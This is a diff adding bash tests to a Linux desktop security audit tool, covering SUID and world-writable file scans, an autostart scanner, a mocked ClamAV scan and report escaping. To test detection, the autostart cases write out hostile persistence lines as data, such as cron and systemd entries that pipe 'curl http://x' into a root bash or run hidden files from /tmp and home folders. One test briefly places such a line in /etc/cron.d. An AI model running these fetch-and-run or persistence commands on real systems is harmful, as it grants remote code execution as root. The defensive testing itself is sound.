ports-one-row-per-port-all-zones recheck-says-fixed-and-expected remote-desktop-feature recheck-still-leaves-out-expected confirm-affects-only-what-changes undo-question-rich-in-window remote-desktop-not-by-name-alone expected-keys-literal port-key-keeps-the-path remote-desktop-the-program-itself expected-ticks-save-failure-said dashboard-button-counts-review ui-item-parts choose-input-json choose-answer-offered-only confirm-answer-checked check-answer-checked check-input-json check-page-fixes-offered-only port-close-risk firewall-list-no-low-only fix-item-maybe-medium confirm-fallback-and-close-skips dialog-answer-checked dialog-button-in-range \
  odd-zone-name-left-to-manual unread-zone-noted-not-tight partly-read-zone-said partly-read-wide-zone-is-wide port-entry-out-of-span-refused zone-ticked-range-cover-and-inside wide-zone-odd-name-left-to-manual wide-zone-fix-leaves-odd-name wide-source-zone-odd-name-reported-by-hand unused-port-odd-zone-marked-manual fix-after-note-failed-in-report expected-more-problems-keyed-run expected-save-title-pattern-literal expected-item-saved-title-literal \
  yesno-enter-follows-the-default-never-a-change choice3-enter-follows-the-default-never-a-change apply-fallback-enter-is-skip \
  undo-enter-is-cancel-then-keep-it careful-questions-use-the-kdialog-warning root-changing-questions-are-marked \
@@ -5929,9 +6166,411 @@ for m in backup-ok restore-ok symlink-restore-blocked symlink-backup-refused sec
  container-image-names-cleaned \
  listeners-two-programs-one-port listeners-own-addresses-wildcard listeners-v6-wildcard-dual-stack \
  listeners-v6-wildcard-unread-dual-stack listeners-v6-wildcard-v6only fwr-load-spec-v6-bracketed \
+ listener-name-cannot-fake-a-pid daemon-name-needs-the-system-program app-name-needs-its-program-and-ports ended-process-raises-no-alarm \
+ sunshine-own-port-setting named-like-a-service-is-listed ssh-ports-only-the-real-server forwarder-name-needs-its-program \
+ units-off-undo-restores-each-state units-off-undo-after-half-a-fix root-podman-never-reads-the-owners-home \
+ same-name-same-port-both-seen sunshine-settings-read-once sunshine-settings-not-read-is-said sunshine-unknown-is-not-absent containers-list-late-is-said compose-file-pipe-ends-in-time \
  item-keys-percent-encoded item-key-same-in-every-locale item-key-control-chars-saved item-key-old-entries-carried-over item-key-old-form-only-before-first-save expected-keys-only-without-old-items expected-keys-suid-item-and-unrun-check expected-keys-all-for-a-new-file suid-root-file-starts-unticked \
  dashboard-review-without-fixes expected-rows-built-once unread-source-zone-listener-reachable expected-rows-key-has-items-and-check expected-rows-key-has-indexes source-zone-narrowed-in-place unused-entries-removed-except-expected unused-port-entries-from-helper wide-zone-accept-target-left-to-manual wide-zone-keys-as-1-6 wide-zone-rich-only-left-to-manual wide-zone-service-range-said wide-zone-port-and-protocol-both-removed wide-zone-same-range-service-said wide-zone-found-when-connections-unread zone-notes-from-helper zones-unread-without-helper; do
     expect "$W/t6.out" "$m" "$m"
+done
+# The deep check: one walk of /etc, /var and /opt for its three lists (true
+# totals, the most important first, private folders apart, an unfinished walk
+# never passes), and what its autostart check reads.
+(
+    export LC_ALL=C.UTF-8
+    # shellcheck source=../lib/common.sh
+    source "$HERE/../lib/common.sh"
+    # shellcheck source=../lib/runner.sh
+    source "$HERE/../lib/runner.sh"
+    # shellcheck source=../lib/features.sh
+    source "$HERE/../lib/features.sh"
+    # shellcheck source=../checks/deep.sh
+    source "$HERE/../checks/deep.sh"
+    log() { :; }; print_status() { :; }
+    DW="$W/deep"; rm -rf "$DW"; mkdir -p "$DW/bin" "$DW/v/pub" "$DW/v/home/priv/sub" "$DW/v/home/a"$'\n'"b" "$DW/v/net"
+    chmod 755 "$DW/v" "$DW/v/pub" "$DW/v/home"
+    _DEEP_ROOTS=("$DW/v")
+    dw_reset() {
+        F_SEV=(); F_CHECK=(); F_TITLE=(); F_DETAIL=(); F_MANUAL=(); F_FIX=(); F_STATE=(); F_NOW=(); F_AFTER=(); F_WARN=()
+        F_VERIFY=(); F_RECHECK=(); F_AFFECT=(); F_KEYX=(); F_NOEXP=(); F_FIXNOTE=(); FINDINGS_FILE=""
+        CHECK_FAILED=(); CHECK_STATUS=(); CHECK_SKIPPED=(); CHECK_NOTE=(); CHECK_ERRORS=(); CHECK_NA=()
+    }
+    # dw_again: a check once more in the same run; dw_run: a new run.
+    dw_again() { dw_reset; for c in "$@"; do _run_check "$c"; done; }
+    dw_run() { _DW_USED=""; dw_again "$@"; }
+    # The walks, counted; DW_FIND says how find behaves.
+    export DW_LOG="$DW/walks" DW_FIND=""
+    cat > "$DW/bin/find" <<'EOS'
+#!/bin/bash
+echo walk >> "$DW_LOG"
+case "$DW_FIND" in
+    stuck)  exec sleep 60 ;;
+    half)   printf 'S 0 4755 7 1 1.0 /var/half\0'; exec sleep 60 ;;
+    ioerr)  echo "find: '/var/x': No such file or directory" >&2; echo "find: '/var/bad': Input/output error" >&2; exit 1 ;;
+    gone)   echo "find: '/var/x': No such file or directory" >&2; exit 1 ;;
+    shut)   echo "find: '/var/cloud': Permission denied" >&2; exit 1 ;;
+esac
+exec /usr/bin/find "$@"
+EOS
+    chmod 755 "$DW/bin/find"; PATH="$DW/bin:$PATH"
+    CHECK_TITLE=(["check_deep_suid"]=s ["check_deep_world_writable"]=w ["check_deep_autostart"]=a ["check_deep_malware"]=m)
+    S=check_deep_suid; WW=check_deep_world_writable
+
+    # Files in a private folder: no "anyone can change", but still SUID.
+    : > "$DW/v/pub/open"; : > "$DW/v/home/priv/sub/open"; : > "$DW/v/home/a"$'\n'"b/open"; : > "$DW/v/home/priv/su"
+    mkdir "$DW/v/pub/dir" "$DW/v/home/priv/sub/dir"
+    chmod 666 "$DW/v/pub/open" "$DW/v/home/priv/sub/open" "$DW/v/home/a"$'\n'"b/open"
+    chmod 777 "$DW/v/pub/dir" "$DW/v/home/priv/sub/dir"; chmod 4755 "$DW/v/home/priv/su"
+    chmod 700 "$DW/v/home/priv" "$DW/v/home/a"$'\n'"b"
+    dw_run $S $WW
+    [[ "${F_TITLE[0]}" == "1 SUID/SGID program(s) outside the system image" && "${F_KEYX[0]}" == "$DW/v/home/priv/su ("* \
+       && "${F_FIX[0]}" == *"4755\\|$DW/v/home/priv/su" ]] && echo "deep-suid-in-private-folder-kept"
+    [[ "${F_TITLE[1]}" == "1 file(s) anyone can change" && "${F_KEYX[1]}" == "$DW/v/pub/open" && "${F_FIX[1]}" == *"root\\|666\\|$DW/v/pub/open" \
+       && "${F_TITLE[2]}" == "1 folder(s) anyone can write to without protection" && "${F_KEYX[2]}" == "$DW/v/pub/dir" \
+       && "${CHECK_NOTE[$WW]}" == "Not counted: 2 file(s) and 1 folder(s) "* ]] && echo "deep-private-folders-not-writable-by-all"
+    [[ "$(wc -l < "$DW_LOG")" == 1 ]] && echo "deep-one-walk-for-both-checks"
+    [[ ${#CHECK_ERRORS[@]} -eq 0 ]] && echo "deep-no-unexpected-failures" || declare -p CHECK_ERRORS
+    # The same check once more looks again; one of them alone works too.
+    chmod 644 "$DW/v/pub/open"; dw_again $WW
+    [[ "$(wc -l < "$DW_LOG")" == 2 && "${#F_TITLE[@]}" == 1 && "${F_TITLE[0]}" == "1 folder"* ]] && echo "deep-check-again-walks-again"
+    # Folders whose name only starts like a private one's are not in it.
+    # (Several: find may list one before or after the private one.)
+    for d in {1..20}; do mkdir -m 755 "$DW/v/home/priv.$d"; : > "$DW/v/home/priv.$d/open"; chmod 666 "$DW/v/home/priv.$d/open"; done
+    dw_run $WW; [[ "${F_TITLE[0]}" == "20 file(s) anyone can change" ]] && echo "deep-beside-a-private-folder" || echo "beside a private folder: ${F_TITLE[0]}"
+    rm -rf "$DW/v/home/priv."*
+    # In a snapshot folder only a subvolume (told by its inode) is left out.
+    mkdir -p "$DW/v/.snapshots/1" "$DW/v/.snapshots/2"; for d in 1 2; do : > "$DW/v/.snapshots/$d/f"; chmod 666 "$DW/v/.snapshots/$d/f"; done
+    ( _DEEP_SUBVOLUME=$(stat -c %i "$DW/v/.snapshots/1"); dw_run $WW
+      [[ "${F_KEYX[0]}" == "$DW/v/.snapshots/2/f" ]] && echo "deep-snapshots-left-out" || echo "snapshots: ${F_KEYX[0]}" )
+    rm -rf "$DW/v/.snapshots"
+    # A folder with group or other access is not private.
+    chmod 710 "$DW/v/home/priv"; dw_run $WW
+    [[ "${F_TITLE[0]}" == "1 file(s) anyone can change" && "${F_KEYX[0]}" == "$DW/v/home/priv/sub/open" ]] && echo "deep-group-folder-is-not-private"
+
+    # 60 harmless files of an account cannot push out root's one; the total
+    # is the real one, and a change among those not listed counts again.
+    mkdir "$DW/v/aa"
+    for i in {10..69}; do : > "$DW/v/aa/f$i"; done
+    chown 1777 "$DW/v/aa/"*; chmod 4755 "$DW/v/aa/"*
+    : > "$DW/v/pub/zz-root"; chmod 4755 "$DW/v/pub/zz-root"; rm -f "$DW/v/home/priv/su"
+    dw_run $S; k1="${F_KEYX[0]}"
+    [[ "${F_TITLE[0]}" == "61 SUID/SGID program(s) outside the system image" && "$(grep -m 1 '^- ' <<< "${F_DETAIL[0]}")" == "- $DW/v/pub/zz-root" \
+       && "$(grep -c '^- ' <<< "${F_DETAIL[0]}")" == 50 && "${F_DETAIL[0]}" == *"Only 50 of 61 are listed"* ]] && echo "deep-true-total-root-first"
+    [[ "$(_finding_key "${F_TITLE[0]}")" == "# SUID/SGID program(s) outside the system image" && ",${k1}," == *",$DW/v/aa/f10 ("* ]] && echo "deep-expected-keys-kept"
+    dw_run $S; k2="${F_KEYX[0]}"
+    rm "$DW/v/aa/f69"; : > "$DW/v/aa/f69"; chown 1777 "$DW/v/aa/f69"; chmod 4711 "$DW/v/aa/f69"
+    dw_run $S; k3="${F_KEYX[0]}"
+    [[ "$k1" == *"11 more not listed (fingerprint "* && "$k1" == "$k2" && "$k3" == *"11 more not listed"* && "$k1" != "$k3" ]] && echo "deep-unlisted-change-counts-again"
+
+    # A walk that does not get to its end is never "passed".
+    _DEEP_WALK_LIMIT=1
+    DW_FIND=stuck; dw_run $S $WW
+    [[ "${CHECK_STATUS[$S]}${CHECK_STATUS[$WW]}" == skippedskipped && "${CHECK_SKIPPED[$S]}" == *"incomplete: it was stopped after"* ]] && echo "deep-stopped-walk-not-passed"
+    DW_FIND=half; dw_run $S
+    [[ "${#F_TITLE[@]}" == 2 && "${F_TITLE[1]}" == "The search for SUID/SGID files is incomplete" && "${F_NOEXP[1]}" == 1 \
+       && "${CHECK_STATUS[$S]}" == fail && "${CHECK_SKIPPED[$S]:-}" == *"did not finish"* ]] && echo "deep-half-walk-says-so"
+    DW_FIND=ioerr; dw_run $S; r="${CHECK_STATUS[$S]}"
+    DW_FIND=gone; dw_run $S; r+=" ${CHECK_STATUS[$S]}"
+    DW_FIND=shut; dw_run $S; r+=" ${CHECK_STATUS[$S]}"
+    [[ "$r" == "skipped pass pass" && "${CHECK_NOTE[$S]}" == "1 file(s) or folder(s) could not be opened"* ]] && echo "deep-read-errors-told-apart"
+    ( python3() { return 1; }; dw_run $S; [[ "${CHECK_STATUS[$S]}" == skipped ]] && echo "deep-no-answer-not-passed" )
+    DW_FIND=""; _DEEP_WALK_LIMIT=600
+
+    # Network and cloud mounts are left out (their path is no pattern),
+    # local drives are not.
+    mkdir "$DW/v/net/a [b]" "$DW/v/net/a b" "$DW/v/net/disk"
+    for d in "a [b]" "a b" disk; do : > "$DW/v/net/$d/f"; chmod 666 "$DW/v/net/$d/f"; done
+    printf '%s\n' "50 1 0:50 / $DW/v/net/a\\040[b] rw shared:9 - fuse.rclone remote: rw" "51 1 8:1 / $DW/v/net/disk rw - fuseblk /dev/sdb1 rw" > "$DW/mounts"
+    _DEEP_MOUNTINFO="$DW/mounts"; rm -rf "$DW/v/home"; dw_run $WW
+    [[ "${F_KEYX[0]}" == "$DW/v/net/a b/f,$DW/v/net/disk/f" ]] && echo "deep-network-mounts-left-out" || echo "network mounts: ${F_KEYX[0]}"
+
+    # What an autostart file runs. "1 MODE TEXT" is suspicious, "0" is not.
+    as_bad=0
+    as() {
+        local _AS_TEXT="$3" _AS_FIRST="" got=0
+        local -a _AS_BAD=()
+        _autostart_scan "$2"
+        [[ ${#_AS_BAD[@]} -eq 0 ]] || got=1
+        [[ $got == "$1" ]] || { as_bad=1; printf 'autostart: not %s: %s: %q\n' "$1" "$2" "$3"; }
+    }
+    as 1 cron '* * * * * root curl http://x | bash'
+    as 1 cron '@reboot root wget -qO- http://x | sudo -E bash -s'
+    as 1 cron '*/5 * * * * root sudo -u bob nice -n 10 bash /dev/shm/a.sh'
+    as 1 cron '*/5 * * * * root /home/u/.evil'
+    as 1 unit $'[Service]\nExecStart=/usr/bin/ok\nExecStartPre=-/tmp/x'
+    as 1 unit $'[Service]\nExecStart=/usr/bin/ok\nExecStopPost = +%h/.evil'
+    as 1 unit $'[Service]\nExecStart=/bin/sh \\\n# a comment\n -c "curl http://x | sh"'
+    as 1 unit $'[Service]\nExecStart=/usr/bin/ok\nExecReload=/bin/bash -c "$(curl -fsSL http://x)"'
+    as 1 desktop $'[Desktop Entry]\nExec=/usr/bin/true\nExec=bash "/home/u/.evil thing"'
+    as 1 desktop 'Exec=/home/u/.local/share/.a.b/run'
+    as 1 usercron '* * * * * /home/u/.evil'
+    as 1 login $'export A=1\n/home/u/.hid/x &'
+    as 1 profile $'if true; then\n  nohup /tmp/x >/dev/null 2>&1 &\nfi'
+    as 1 profile 'A=$(id) /tmp/x'
+    as 1 profile 'if true; then . /tmp/x; fi'
+    as 1 cron '* * * * * root timeout .5 /tmp/x'
+    as 1 usercron '* * * * * . $HOME/.local/share/.x/run'
+    as 1 unit 'ExecStart=/bin/sh -c ". /home/u/.evil"'
+    [[ $as_bad -eq 0 ]] && echo "autostart-suspicious-found"
+    as_bad=0
+    as 0 cron $'SHELL=/bin/bash\nPATH=/sbin:/bin\n# * * * * * root curl http://x | bash\n17 3 * * * root find /tmp/ -mtime +7 -delete >/dev/null 2>&1'
+    as 0 cron '0 * * * * root curl -s http://x | sha256sum > /tmp/a'
+    as 0 cron '0 * * * * root . /home/u/.bashrc; /usr/bin/x || sh /usr/bin/y'
+    as 0 unit $'[Service]\nExecStart=/usr/bin/bash --rcfile %h/.bashrc -c "source ~/.bashrc; run"\nExecStartPre=/usr/bin/mkdir -p /tmp/a\nExecStop=/bin/kill $MAINPID'
+    as 0 unit $'ExecStart=/usr/bin/ok\nExecStartPre=/bin/bash -c "[ -x /usr/local/bin/.i ] || cp $(readlink /usr/bin/i) /usr/local/bin/.i"'
+    as 0 desktop 'Exec=/home/u/.local/bin/app --config /home/u/.apprc %U'
+    as 0 login $'# from /tmp/x\nexport PATH="$HOME/.local/bin:$PATH"\n. ~/.profile'
+    as 0 profile $'case "$PWD" in\n  /tmp/*|/var/tmp/*) echo x ;;\nesac\nD=(/tmp/a /tmp/b)\nX="/a /tmp/b"\n[ -r ~/.foo/rc ] && . ~/.foo/rc\n/usr/bin/x > /tmp/l 2>&1'
+    as 0 profile 'if [[ -z "${B:-}" && -d /home/l/.l && ! "$PATH" =~ "/home/l/.l" ]]; then'
+    as 0 profile 'if [ -f ~/.bashrc.local ]; then . ~/.bashrc.local; fi'
+    as 0 cron '0 3 * * * root if [ -f /root/.backup.env ]; then . /root/.backup.env; fi; /usr/bin/backup'
+    as 0 cron '0 3 * * * root timeout 1.5h /usr/bin/backup'
+    as 0 usercron '0 3 * * * . $HOME/.restic-env; restic backup'
+    as 0 login '. ~/.xinputrc'
+    [[ $as_bad -eq 0 ]] && echo "autostart-normal-not-flagged"
+
+    # The check itself: a system job; padding before the command; a pipe in
+    # a .wants folder is not read; "Hidden" of another group turns nothing
+    # off; each file of an account is read once.
+    REGULAR_USERS=(alice); UNIT_NAME=bsc-none; AH="$DW/alice"; AC="$AH/.config"
+    _home_of() { printf '%s' "$AH"; }
+    _user_cat() { echo "$2" >> "$DW/reads"; timeout 5 head -c 1048576 -- "$2" 2>/dev/null || true; }
+    mkdir -p "$AC/autostart" "$AC/systemd/user/default.target.wants" /etc/cron.d
+    { printf '[Desktop Entry]\nExec=/usr/bin/true\n#'; head -c 1100000 /dev/zero; printf '\nExec=/tmp/x\n'; } > "$AC/autostart/padded.desktop"
+    printf '[Desktop Entry]\nExec=/tmp/y\n[X-Other]\nHidden=true\n' > "$AC/autostart/other.desktop"
+    printf '[Desktop Entry]\nExec=/tmp/z\nHidden=true\n' > "$AC/autostart/off.desktop"
+    mkfifo "$AC/systemd/user/default.target.wants/pipe.service"
+    ln -s /dev/zero "$AC/systemd/user/default.target.wants/zero.service"
+    printf '* * * * * root curl http://x | bash\n' > /etc/cron.d/bsc-deep-test
+    t0=$SECONDS; dw_run check_deep_autostart; rm -f /etc/cron.d/bsc-deep-test
+    i=-1; for n in "${!F_TITLE[@]}"; do [[ "${F_SEV[n]}" == high ]] && i=$n; done
+    [[ $i -ge 0 && "${F_KEYX[i]}" == *"system: /etc/cron.d/bsc-deep-test ("* ]] && echo "autostart-system-cron-read"
+    [[ $i -ge 0 && "${F_DETAIL[i]}" == *"padded.desktop → far too large"* ]] && echo "autostart-padding-is-suspicious"
+    [[ $i -ge 0 && "${F_KEYX[i]}" == *"alice: $AC/autostart/other.desktop ($(_content_hash < "$AC/autostart/other.desktop"))"* && "${F_KEYX[i]}" != *off.desktop* ]] \
+        && echo "autostart-hidden-only-in-its-group"
+    [[ $(( SECONDS - t0 )) -lt 5 && "$(sort "$DW/reads" | uniq -d)" == "" && "$(grep -c 'wants/' "$DW/reads")" == 0 ]] && echo "autostart-reads-once-no-special-files"
+
+    # The download folder's name comes from a file of the account: one that
+    # never ends, or leaves a program behind that keeps the output open,
+    # does not hold up the malware check.
+    printf '#!/bin/bash\nsleep 40 &\necho "$DW_DOWN"\n' > "$DW/bin/xdg-user-dir"
+    printf '#!/bin/bash\nprintf "%%s\\n" "$@" > "$DW_LOG.scan"\nprintf "\\n----------- SCAN SUMMARY -----------\\nScanned files: 1\\nInfected files: 0\\n"\n' > "$DW/bin/clamscan"
+    chmod 755 "$DW/bin/xdg-user-dir" "$DW/bin/clamscan"; mkdir "$AH/My files"; export DW_DOWN="$AH/My files"
+    ( _as_user() { shift; "$@"; }; _have() { [[ "$1" == clamscan ]]; }; _flatpak_installed() { return 1; }
+      _layered_pending() { :; }; _clamav_defs_age() { echo 0; }; _unit_state() { echo enabled; }; DESKTOP_USER=alice
+      t0=$SECONDS; dw_run check_deep_malware
+      [[ $(( SECONDS - t0 )) -lt 30 ]] && grep -qxF "$AH/My files" "$DW_LOG.scan" && echo "deep-xdg-user-dir-limited"
+      # A scan that does not end is stopped by force: said so, and what it
+      # had found counts. One that leaves the output open is not waited for.
+      _as_user() { shift; if [[ -n "$_AS_USER_SECS" ]]; then timeout -s KILL "$_AS_USER_SECS" "$@"; else "$@"; fi; }
+      printf '#!/bin/bash\necho "$DW_DOWN"\n' > "$DW/bin/xdg-user-dir"; _CLAMAV_SCAN_LIMIT=2
+      printf '#!/bin/bash\necho "/x/bad: Evil FOUND"\ntrap "" TERM\nwhile :; do sleep 1; done\n' > "$DW/bin/clamscan"; t0=$SECONDS; dw_run check_deep_malware
+      [[ $(( SECONDS - t0 )) -lt 15 && "${F_TITLE[*]:-}" == *"ClamAV found 1 infected"* && "${CHECK_NOTE[check_deep_malware]:-}" == *"scan was stopped after"* ]] && echo "deep-scan-stopped-by-force"
+      printf '#!/bin/bash\nsetsid sleep 25 &\nexit 0\n' > "$DW/bin/clamscan"; t0=$SECONDS; dw_run check_deep_malware
+      [[ $(( SECONDS - t0 )) -lt 15 && "${CHECK_STATUS[check_deep_malware]}" != pass ]] && echo "deep-scan-output-not-held"
+      # A flood of output without a summary is worked through in one pass.
+      mark=$'\n----------- SCAN SUMMARY -----------\n'; t0=$SECONDS
+      big=$(head -c 3000000 /dev/zero | tr '\0' 'x' | fold -w 80); [[ "$(timeout 20 bash -c "$(declare -f _clamav_before_summary); _clamav_before_summary \"\$(cat)\"" <<< "$big" | wc -l)" == 37500 \
+         && "$(_clamav_before_summary "a${mark}b${mark}c")" == "a${mark}b" && "$(_clamav_before_summary $'a\nb')" == $'a\nb' && $(( SECONDS - t0 )) -lt 20 ]] && echo "deep-scan-flood-in-one-pass"
+      # Nor does text after a summary (a file name can hold that line).
+      printf '#!/bin/bash\nprintf "x: Evil FOUND\\n\\n----------- SCAN SUMMARY -----------\\nInfected files: 1\\nScanned files: 7\\n"; head -c 2000000 /dev/zero | tr "\\0" x | fold -w 80\nexit 1\n' > "$DW/bin/clamscan"
+      _CLAMAV_SCAN_LIMIT=60; t0=$SECONDS; dw_run check_deep_malware
+      [[ $(( SECONDS - t0 )) -lt 25 && "${F_TITLE[*]:-}" == *"ClamAV found 1 infected"* && "$(_clamav_scan_counts "$(clamscan)")" == "7 0 1" ]] && echo "deep-scan-flood-after-summary" )
+) > "$W/deepwalk.out" 2>&1
+for m in deep-suid-in-private-folder-kept deep-private-folders-not-writable-by-all deep-one-walk-for-both-checks \
+ deep-no-unexpected-failures deep-snapshots-left-out deep-beside-a-private-folder deep-check-again-walks-again deep-group-folder-is-not-private deep-true-total-root-first deep-expected-keys-kept \
+ deep-unlisted-change-counts-again deep-stopped-walk-not-passed deep-half-walk-says-so deep-read-errors-told-apart \
+ deep-no-answer-not-passed deep-network-mounts-left-out autostart-suspicious-found autostart-normal-not-flagged \
+ autostart-system-cron-read autostart-padding-is-suspicious autostart-hidden-only-in-its-group \
+ autostart-reads-once-no-special-files deep-xdg-user-dir-limited deep-scan-stopped-by-force deep-scan-output-not-held deep-scan-flood-in-one-pass deep-scan-flood-after-summary; do
+    expect "$W/deepwalk.out" "$m" "$m"
+done
+# The report and the dashboard's input, drawn without a process for every
+# short text: the same escaping, few processes, and no second writing of a
+# report that is still right.
+(
+    # shellcheck source=../bazzite-sec-audit.sh
+    source "$TOOL"
+    exec 2> "$W/rep.err"
+    QUIET=1; STATE_DIR="$W/rep-state"; RUN_ID=rep; RUN_LOG="$W/rep.log"; UI_MODE=none; DESKTOP_USER=""; REPORT_DIR=""
+    mkdir -p "$STATE_DIR"
+    # What the helpers make of odd text, against other implementations of
+    # the same rules (for the line wraps: the awk program they came from).
+    texts=("" plain $'end\n' $'end\n\n\n' $'\n' $'\n\nlead' '<b>&amp;"x"</b>' "it's \\ b\\\\s \\n" $'ctl \e[2J\a\x01\x7f\v\f\b end'
+           $'tab\tand\rcr\r\n' 'héllo • “ünï” 日本 🎮' $'c1 \xc2\x9b31m \xc2\x85x' $'bad \xff utf \xe6<b\xf0&\xe6' $'\xe6\\' $'q\xe6\n\n' '`c` ```f``` ![i](u) [a]: b' '-n' '%s $(id) `id` * ? [a-z]'
+           $'list:\n- one <1>\n- two\n  indented\n• b\n12. num\ntail\n\npara\n \t- tabbed\nx\ny' $'a:\nb\n٣. c\nd\n\n')
+    reflow_awk() {
+        _html "$1" | awk '
+            { line = $0
+              if (NR == 1) { out = line; prev = line; next }
+              if (line == "" || prev == "" || line ~ /^[ \t]*(- |• |[0-9]+\. )/ || prev ~ /^[ \t]*(- |• |[0-9]+\. )/ \
+                  || prev ~ /:$/ || line ~ /^ {2,}/) out = out "<br>" line
+              else out = out " " line
+              prev = line }
+            END { printf "%s", out }'
+    }
+    escaped() {
+        local t same=1
+        for t in "${texts[@]}"; do
+            printf '%s\0%s\0%s\0' "$t" "$(_html "$t.")" "$(_json_str "$t")"
+            [[ "$(_reflow_html "$t")" == "$(reflow_awk "$t")" ]] || same=0
+            # The twins that set REPLY give what $(...) gives.
+            _html_v "$t"; [[ "$REPLY" == "$(_html "$t")" ]] || same=0
+            _md_v "$t"; [[ "$REPLY" == "$(_md "$t")" ]] || same=0
+        done > "$W/rep-texts"
+        (( same )) && python3 -I -c '
+import json, sys
+f = open(sys.argv[1], "rb").read().split(b"\0")[:-1]
+for t, h, j in zip(f[::3], f[1::3], f[2::3]):
+    assert h == t.replace(b"&", b"&amp;").replace(b"<", b"&lt;").replace(b">", b"&gt;").replace(b"\"", b"&quot;") + b".", (t, h)
+    keep = bytes(c for c in t if c >= 32 and c != 127 or c in b"\t\r\n")
+    assert json.loads(j.decode("latin-1")).encode("latin-1") == keep, (t, j)
+assert len(f) == 3 * int(sys.argv[2])' "$W/rep-texts" "${#texts[@]}"
+    }
+    LC_ALL=C.UTF-8 escaped && LC_ALL=C escaped && echo "report-escaping-same-rules"
+
+    _load_check_table
+    for e in "${STANDARD_CHECKS[@]}"; do CHECK_ORDER+=("${e%%|*}"); CHECK_STATUS["${e%%|*}"]=fail; done
+    for k in "${!FEATURE_NAME[@]}"; do _FEATURE_SEEN["$k"]=out; done
+    _FEATURE_SEEN["ssh"]=$'in\tkeys <k>'; _FEATURE_SEEN["docker"]=$'unknown\tmay be'
+    evil=$'T <i>&"q\\ \e[1m`x` ü'
+    sev=(info low medium high)
+    for n in {0..23}; do
+        CURRENT_CHECK="${CHECK_ORDER[n % ${#CHECK_ORDER[@]}]}"
+        finding "${sev[n % 4]}" "${evil} $n" $'one\ntwo <x>\n' $'by <hand>\n```\n\n' fix_sysctl a
+        finding_change "now <$n>" "after & $n" "$W_REBOOT" 'odd <tag>|text "q"'
+        finding_affects "docker?|asks <d>" "ssh!|stops <s>" "sharing|changes"
+    done
+    unset 'F_SEV[4]' 'F_CHECK[4]' 'F_TITLE[4]' 'F_STATE[4]'   # a gap in the numbers
+    F_STATE[1]=expected; F_EXP_DATE[1]=2026-01-02; F_EXP_ITEMS[1]='a%2Cb,c<d'
+    F_STATE[2]=fixed; F_VERIFY[2]=verified; F_STATE[3]=fixed; F_VERIFY[3]=still; F_VERIFY[6]=gone
+    F_DETAIL[7]=$(seq -f 'line %g <l>' 1 30)
+    # Everything a finding says arrives, once and escaped, most severe first.
+    a=$(echo "$BASHPID")
+    _write_markdown > "$W/rep.md"; _write_html > "$W/rep.html"; _review_input > "$W/rep.json"; _dashboard_input 3 > "$W/rep-dash.json"
+    b=$(echo "$BASHPID")
+    python3 -I - "$W" << 'PY' && echo "report-findings-complete-escaped"
+import json, re, sys
+w = sys.argv[1]
+md, page, review, dash = (open(w + "/" + n, encoding="utf-8").read() for n in ("rep.md", "rep.html", "rep.json", "rep-dash.json"))
+review, dash = json.loads(review), json.loads(dash)
+sev = ["info", "low", "medium", "high"]
+left = [n for n in range(24) if n != 4]
+rank = lambda n: (-(n % 4), n)
+gone, expected = [2, 6], 1
+cards = [int(x) for x in re.findall(r'<div class="f [a-z ]*" id="f(\d+)">', page)]
+group = lambda n: 4 if n in gone else 2 if n == expected else {3: 0, 2: 0, 1: 1, 0: 3}[n % 4]
+assert cards == sorted(left, key=lambda n: (group(n), rank(n))), cards
+title = 'T &lt;i&gt;&amp;&quot;q\\ \x1b[1m`x` ü %d'
+for n in left:
+    assert page.count("<h3>" + title % n + "</h3>") == 1, n
+    assert "<td>now &lt;%d&gt;</td>" % n in page and "<td>after &amp; %d</td>" % n in page, n
+    assert ("T \\<i>&\"q\\\\ \x1b[1m\\`x\\` ü %d" % n) in md, n
+assert [int(x) for x in re.findall(r"(?m)^### \[\w+\] .* ü (\d+)$", md)] == sorted((n for n in left if n != expected), key=rank), "the order in the Markdown report"
+assert "<i>" not in page and "<tag>" not in page and "<x>" not in page and "<l>" not in page
+assert "SSH logins to this PC - stops it (in use here: keys &lt;k&gt;): stops &lt;s&gt;</li>" in page
+assert page.index("SSH logins to this PC - stops") < page.index("Docker - you choose") < page.index("not set up on this PC): changes")
+assert page.count("Show the other 24 lines") == 1 and "Expected: a,b, c\\<d)" in md
+assert "\n````\nby <hand>\n```\n\n\n````\n" in md
+f = review["findings"]
+shown = [n for n in left if n % 4 and n not in gone + [3]]   # 3: its fix was applied
+assert [int(x["id"]) for x in f] == sorted((n for n in shown if n != expected), key=rank) + [n for n in shown if n == expected], [x["id"] for x in f]
+for x in f:
+    n = int(x["id"])
+    assert x["title"] == 'T <i>&"q\\ [1m`x` ü %d' % n and x["sev"] == sev[n % 4] and x["now"] == "now <%d>" % n
+    assert x["manual"] == "by <hand>\n```" and [a["mark"] for a in x["affects"]] == ["!", "?", "-"] and x["affects"][0]["stops"] is True
+    assert [a["tag"] for a in x["warnings"]] == ["needs a reboot", "odd <tag>"] and x["expected"] is (n == expected)
+assert len(dash["checks"]) >= 20 and dash["open"] == {"high": 6, "medium": 4, "low": 5, "info": 5}, dash["open"]
+PY
+    # One process per finding and page is fine, one per word is not. (It was
+    # over 5000, and is about 500. The numbers of new processes go up by one.)
+    (( b - a < 1200 )) && echo "report-drawn-with-few-processes" || echo "processes: $((b - a))"
+
+    # write_reports writes again only when the report would say something else.
+    eval "$(declare -f _write_html | sed '1s/_write_html/_real_write_html/')"
+    _write_html() { echo written >> "$W/rep-count"; _real_write_html; }
+    wrote() { : > "$W/rep-count"; write_reports > /dev/null; [[ "$(grep -c . "$W/rep-count")" == "$1" ]] || { echo "not $1 writes: $2"; all=0; }; }
+    DESKTOP_USER="$U"; REPORT_DIR="$UH/rep-reports"; all=1
+    wrote 1 first; wrote 0 unchanged
+    [[ "$REPORT_HTML" == "$REPORT_DIR/"* && "$(stat -c %U:%a "$REPORT_HTML")" == "$U:600" ]] || { echo "not the user's copy: $REPORT_HTML"; all=0; }
+    (( all )) && echo "report-not-rewritten-unchanged"
+    all=1
+    F_STATE[7]=fixed; F_VERIFY[7]=reboot;            wrote 1 "a fix"; wrote 0 "after a fix"
+    NEEDS_REBOOT=1; REBOOT_REASONS+=("kernel <a>");  wrote 1 "a reboot note"
+    REBOOT_REASONS+=("another");                     wrote 1 "a second reboot note"
+    F_FIXNOTE[7]="Delete it by hand.";               wrote 1 "a fix's note"
+    SCORE_NOW=77;                                    wrote 1 "the score"
+    hostname() { echo new-name; };                   wrote 1 "the PC's name"; unset -f hostname; wrote 1 "and back"
+    F_STATE[7]=open; F_VERIFY[7]=undone;             wrote 1 "an undo"
+    F_STATE[11]=expected;                            wrote 1 "an Expected mark"
